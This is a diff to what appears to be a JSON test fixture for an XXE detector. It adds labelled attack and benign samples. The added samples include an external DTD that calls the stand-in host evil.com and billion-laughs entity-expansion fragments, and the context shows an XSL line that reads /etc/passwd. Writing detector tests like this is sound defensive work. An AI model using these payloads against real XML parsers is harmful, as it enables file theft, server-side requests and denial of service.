@@ -121,12 +121,28 @@
    [
     "_raw",
     "<!DOCTYPE foo SYSTEM \"http://www.w3.org.evil.example/x.dtd\"><foo/>"
+   ],
+   [
+    "q",
+    "<!DOCTYPE r SYSTEM \"http://evil.com/x.dtd\">"
    ]
   ],
   "xxe.xsl_probe": [
    [
     "_raw",
     "<xsl:value-of select=\"system-property('xsl:vendor')\"/>"
+   ]
+  ],
+  "xxe.entity_internal": [
+   [
+    "q",
+    "<!ENTITY a \"&b;&b;&b;&b;\">"
+   ]
+  ],
+  "xxe.entity_bomb": [
+   [
+    "q",
+    "<!ENTITY lol2 \"&lol;&lol;&lol;&lol;\">"
    ]
   ]
  },
@@ -154,6 +170,16 @@
   [
    "q",
    "<xsl:copy-of select=\"document('/etc/passwd')\"/>",
+   "xxe"
+  ],
+  [
+   "q",
+   "<!ENTITY a \"&b;&b;&b;&b;\">",
+   "xxe"
+  ],
+  [
+   "q",
+   "<!DOCTYPE r SYSTEM \"http://evil.com/x.dtd\">",
    "xxe"
   ]
  ],
@@ -205,6 +231,10 @@
   [
    "_raw",
    "<!DOCTYPE web-app PUBLIC \"-//Sun Microsystems, Inc.//DTD Web Application 2.3//EN\" \"http://java.sun.com/dtd/web-app_2_3.dtd\"><web-app/>"
+  ],
+  [
+   "q",
+   "<!ENTITY nbsp \"&#160;\">"
   ]
  ]
 }
